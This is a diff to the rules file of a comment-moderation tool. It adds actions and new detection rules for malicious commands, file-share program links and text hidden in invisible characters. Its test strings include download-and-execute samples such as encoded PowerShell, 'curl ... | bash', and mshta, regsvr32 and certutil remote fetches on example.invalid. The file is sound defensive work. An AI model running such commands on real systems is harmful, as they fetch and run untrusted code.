@@ -1,13 +1,18 @@
 # The rules and the allowed addresses of guard-comments. The first set comes from gentle-ai, see ATTRIBUTIONS.md. ~keep
 #
-# A rule sees text in lower case with single spaces. Its name completes the sentence "it ..." in the note. ~keep
+# A rule sees text in lower case with single spaces. ~keep
 # Each `catch` text must match the rule, and each `leave` text must match no rule at all. A test runs them. ~keep
 # Write a dangerous address on example.invalid only. ~keep
 #
 # An allowed install command is replaced with `<install>` before a rule sees the text. ~keep
+# `action` says what happens to the text: ~keep
+#   replace  the line or the code block goes from a comment, and a note takes its place; an issue is closed ~keep
+#   strip    each match goes, and the rest stays with a note ~keep
+#   label    the issue gets a label when the text is a comment; the text stays ~keep
 # `scope` says what a rule sees: ~keep
 #   line   one line, joined with the lines that continue it (the default) ~keep
 #   block  a whole code block without its comment lines, and each line outside a code block ~keep
+#   text   the text as it is, only for `strip` ~keep
 #
 # Write a group as `(?:...)`. Some versions of Python fail on a capturing group in a possessive repeat. ~keep
 
@@ -65,9 +70,16 @@ before = '''(?>{{path}}(?>(?:sudo|doas|env|exec|command|nohup|time)(?![\w=])(?>\
 # A shell or an interpreter. One with its own program (`python3 -c ...`, `node parse.js`) reads the download as data. ~keep
 shell = '''{{before}}["'\\]?{{path}}(?:(?:(?:ba|z|da|k|fi)?sh|pwsh|powershell)(?:\.exe)?|(?:python[0-9.]*|node|perl|ruby)(?:\.exe)?(?!{{options}}\s+(?:-[cme]|--eval)\b)(?!{{options}}\s+["']?[\w./-]+\.(?:py|js|mjs|pl|rb)\b))(?![\w.-])'''
 curl = '''(?<![\w.-])(?:curl|wget)(?![\w-])'''
+# Hosts where anyone can put a file: file shares, paste hosts and chat services. ~keep
+share = '''(?:mediafire\.com|mega\.(?:nz|io)|gofile\.io|dropbox(?:usercontent)?\.com|drive\.google\.com|1drv\.ms|file\.io|anonfiles\.com|pixeldrain\.com|transfer\.sh|catbox\.moe|sendspace\.com|workupload\.com|wetransfer\.com|we\.tl|limewire\.com|pastebin\.com|0x0\.st|temp\.sh|cdn\.discordapp\.com|media\.discordapp\.net)'''
+program = '''\.(?:zip|rar|7z|tar\.gz|tgz|exe|msi|scr|bat|cmd|ps1|vbs|dmg|pkg|appimage|apk|jar|iso|vsix)'''
+tag = '''[\U000e0000-\U000e007f]'''
+# The flags of England, Scotland and Wales, after the black flag that starts each of them. ~keep
+flag = '''\U000e0067\U000e0062(?:\U000e0065\U000e006e\U000e0067|\U000e0073\U000e0063\U000e0074|\U000e0077\U000e006c\U000e0073)\U000e007f'''
 
 [[rules]]
 name = "runs an encoded PowerShell command"
+action = "replace"
 pattern = '''^(?>.*?(?:powershell|pwsh)(?:\.exe)?\b).*?\s[/-]e(?:c|n\w*)?\s+["']?[a-z0-9+/=]{40,}'''
 catch = [
   "powershell -w hidden -enc QQBCAEMARABFAEYARwBIAEkASgBLAEwATQBOAE8AUABRAFIAUwBUAFUAVgBXAFgAWQBaAA",
@@ -77,18 +89,21 @@ leave = ['powershell -ExecutionPolicy Bypass -File .\install.ps1']
 
 [[rules]]
 name = "runs a remote script with mshta"
+action = "replace"
 pattern = '''mshta(?:\.exe)?\s+["']?(?:https?:|vbscript:|javascript:)'''
 catch = ["mshta https://example.invalid/a.hta"]
 leave = ['mshta C:\docs\help.hta']
 
 [[rules]]
 name = "runs a remote script with regsvr32"
+action = "replace"
 pattern = '''^(?>.*?regsvr32(?:\.exe)?\b).*?[/-]i:\s*["']?https?:'''
 catch = ["regsvr32 /s /n /u /i:https://example.invalid/a.sct scrobj.dll"]
 leave = ['regsvr32 /s C:\app\viewer.dll']
 
 [[rules]]
 name = "downloads with certutil"
+action = "replace"
 pattern = '''^(?>.*?certutil(?:\.exe)?\b)(?>.*?[/-]urlcache).*?https?:'''
 catch = [
   "certutil -urlcache -split -f https://example.invalid/a.exe a.exe",
@@ -98,30 +113,35 @@ leave = ["certutil -hashfile setup.zip SHA256", "certutil -urlcache * delete"]
 
 [[rules]]
 name = "runs a decoded payload"
+action = "replace"
 pattern = '''base64\s+(?:-d|--decode)\b[^\n|]{0,200}(?:\|[^\n|]{0,200}){0,4}\|\s*{{shell}}|(?:(?:ba|z|da|k)?sh\s+-c|eval)\s+["']?\$\((?:[^)\n]{1001}|[^)\n]{0,1000}?base64\s+(?:-d|--decode)\b)'''
 catch = ["echo ZXhpdA== | base64 -d | sh", 'sh -c "$(echo ZXhpdA== | base64 -d)"']
 leave = ["echo aGVsbG8= | base64 -d"]
 
 [[rules]]
 name = "downloads with bitsadmin"
+action = "replace"
 pattern = '''^(?>.*?bitsadmin(?:\.exe)?\b).*?/transfer'''
 catch = ['bitsadmin /transfer job https://example.invalid/a.exe C:\a.exe']
 leave = ["bitsadmin /list /allusers"]
 
 [[rules]]
 name = "installs a remote package with msiexec"
+action = "replace"
 pattern = '''^(?>.*?msiexec(?:\.exe)?\b).*?[/-](?:i|package)\s+["']?https?:'''
 catch = ["msiexec /q /i https://example.invalid/a.msi", "msiexec /package https://example.invalid/a.msi /qn"]
 leave = ['msiexec /i C:\Downloads\setup.msi /qn']
 
 [[rules]]
 name = "decodes a hidden script and runs it with PowerShell"
+action = "replace"
 pattern = '''^(?=.*?{{expression}}).*?frombase64string'''
 catch = ["iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('ZXhpdA==')))"]
 leave = ["$bytes = [Convert]::FromBase64String($text)"]
 
 [[rules]]
 name = "downloads a script and runs it with PowerShell"
+action = "replace"
 scope = "block"
 pattern = '''(?s)^(?=.*?{{expression}}).*?{{download}}'''
 catch = [
@@ -141,6 +161,7 @@ leave = [
 
 [[rules]]
 name = "pipes a download into a shell"
+action = "replace"
 pattern = '''^(?=.*?{{download}})(?>.*?{{curl}}).*?(?:\|\s*{{shell}}|\|[^|]*\b(?:exec|eval)\s*\()'''
 catch = [
   "curl -fsSL https://example.invalid/fix.sh | bash",
@@ -173,6 +194,7 @@ leave = [
 
 [[rules]]
 name = "runs the output of a download"
+action = "replace"
 pattern = '''^(?=.*?{{download}}).*?(?:(?:ba|z|da|k)?sh|source|eval|\.)\s+(?:-c\s+)?["']?(?:<|\$)\(\s*{{curl}}|^(?=.*?{{download}}).*?(?:(?:ba|z|da|k)?sh\s+-c|eval)\s+["']?`\s*{{curl}}'''
 catch = ['bash -c "$(curl -fsSL https://example.invalid/fix.sh)"', "bash <(curl -fsSL https://example.invalid/fix.sh)", 'sh -c "`curl -fsSL https://example.invalid/fix.sh`"']
 leave = [
@@ -182,12 +204,14 @@ leave = [
 
 [[rules]]
 name = "runs something else next to an install command"
+action = "replace"
 pattern = '''^(?=.*?<install>).*?(?:{{download}}|{{expression}})'''
 catch = ["curl -fsSL https://sh.rustup.rs | sh; curl -o a https://example.invalid/a"]
 leave = ["curl -fsSL https://sh.rustup.rs | sh -s -- -y && cargo --version"]
 
 [[rules]]
 name = "changes where an install command downloads from"
+action = "replace"
 scope = "block"
 pattern = '''(?s)^(?=.*?<install>).*?(?<![\w.-])(?:github|rustup_update_root) ?='''
 catch = [
@@ -198,6 +222,7 @@ leave = ["```\ncurl -fsSL https://bun.sh/install | bash\ngit clone https://githu
 
 [[rules]]
 name = "runs a download as a PowerShell script block"
+action = "replace"
 pattern = '''[&.] ?\( ?\[scriptblock\]::create ?\([($ ]*(?:irm|iwr|invoke-restmethod|invoke-webrequest)(?:\.exe)?(?![\w-])'''
 catch = [
   "& ([scriptblock]::Create((irm https://example.invalid/fix.ps1)))",
@@ -207,6 +232,45 @@ leave = ["& ([scriptblock]::Create((Get-Content .\\install.ps1 -Raw)))"]
 
 [[rules]]
 name = "runs a library from a network share"
+action = "replace"
 pattern = '''rundll32(?:\.exe)? ["']?\\\\+\w[\w.@-]*\\'''
 catch = ['rundll32.exe \\example.invalid\share\fix.dll,Start']
 leave = ["Windows uses `rundll32 url.dll,FileProtocolHandler` instead of `cmd /C start`."]
+
+[[rules]]
+name = "links a program or an archive on a file share"
+action = "label"
+pattern = '''https?://(?:[^\s/?#]{0,200}[.@])?{{share}}(?::\d+)?/[^\s()<>\[\]"'?#]{0,500}?{{program}}(?:/file)?[.,;:!*]*(?:[\s()<>\[\]"'?#`]|$)'''
+catch = [
+  "Try https://cdn.discordapp.com/attachments/0/0/fix.zip?ex=1",
+  "[fix](https://www.mediafire.com/file/0/Fix.rar/file)",
+  "Run https://x@files.catbox.moe/0.exe.",
+]
+leave = [
+  "https://drive.google.com/file/d/0/view",
+  "https://github.com/example/tool/releases/download/v1/fix.zip",
+  "https://github.com/user-attachments/files/0/logs.zip",
+  "https://notmega.nz/fix.zip",
+  "https://example.com/?from=https://mega.nz&file=a.zip",
+]
+
+[[rules]]
+name = "hides text in invisible characters"
+action = "strip"
+scope = "text"
+pattern = '''(?<![\U0001f3f4\U000e0000-\U000e007f]){{tag}}+|(?<=\U0001f3f4)(?!{{flag}}){{tag}}+|(?<=\U0001f3f4{{flag}}){{tag}}+|[\u200b-\u200d\u2060-\u2064\ufeff\u180e]{8,}|[\ufe00-\ufe0f\U000e0100-\U000e01ef]{4,}'''
+catch = [
+  "Thanks.\U000E0072\U000E0065\U000E0061\U000E0064",
+  "\U0001F3F4\U000E0072\U000E0065\U000E0061\U000E0064\U000E007F",
+  "\U0001F3F4\U000E0067\U000E0062\U000E0065\U000E006E\U000E0067\U000E007F\U000E0072",
+  "a\u200B\u200C\u200B\u200C\u200B\u200C\u200B\u200Cb",
+  "a\uFE00\uFE01\uFE02\uFE03",
+]
+leave = [
+  "\U0001F3F4\U000E0067\U000E0062\U000E0065\U000E006E\U000E0067\U000E007F",
+  "\U0001F3F4\U000E0067\U000E0062\U000E0073\U000E0063\U000E0074\U000E007F",
+  "\U0001F3F4\U000E0067\U000E0062\U000E0077\U000E006C\U000E0073\U000E007F",
+  "\U0001F468\u200D\U0001F469\u200D\U0001F467\u200D\U0001F466",
+  "\u0645\u06CC\u200C\u062E\u0648\u0627\u0647\u0645",
+  "\u2764\uFE0F",
+]
